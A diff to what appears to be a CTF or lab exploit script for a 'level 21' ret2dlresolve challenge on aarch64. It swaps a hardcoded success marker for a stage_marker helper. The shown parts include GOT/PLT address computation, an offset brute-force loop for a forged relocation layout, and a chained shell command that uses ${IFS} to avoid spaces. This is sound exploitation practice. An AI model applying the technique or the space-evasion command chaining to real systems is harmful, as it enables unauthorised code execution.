@@ -2,6 +2,8 @@
 
 from .common import *  # noqa: F401,F403
 
+from . import marker as stage_marker
+
 def run_level21() -> bool:
     """ret2dlresolve。libc のアドレスを漏らさずに動的リンカへ system を解決させる。
 
@@ -24,7 +26,7 @@ def run_level21() -> bool:
     got2 = elf.get_section_by_name(".got.plt").header.sh_addr + 16
     plt0 = elf.get_section_by_name(".plt").header.sh_addr
 
-    cmd = b"id;uname${IFS}-m;echo${IFS}PWNED_DLRESOLVE_AARCH64${IFS}OK"
+    cmd = f"id;uname${{IFS}}-m;echo${{IFS}}{stage_marker(21)}${{IFS}}OK".encode()
     layout = None
     for sym_off in range(8, 400, 24):
         for rela_off in range(0, 400, 8):
@@ -78,7 +80,7 @@ def run_level21() -> bool:
     out = io.recvall(timeout=6).decode(errors="replace")
     log.success(f"sym_index={layout['sym_index']} F={layout['F']:#x} plt0={plt0:#x}（libc のリーク無し）")
     print(out[-200:])
-    return "PWNED_DLRESOLVE_AARCH64 OK" in out
+    return f"{stage_marker(21)} OK" in out
 
 
 def run() -> bool:
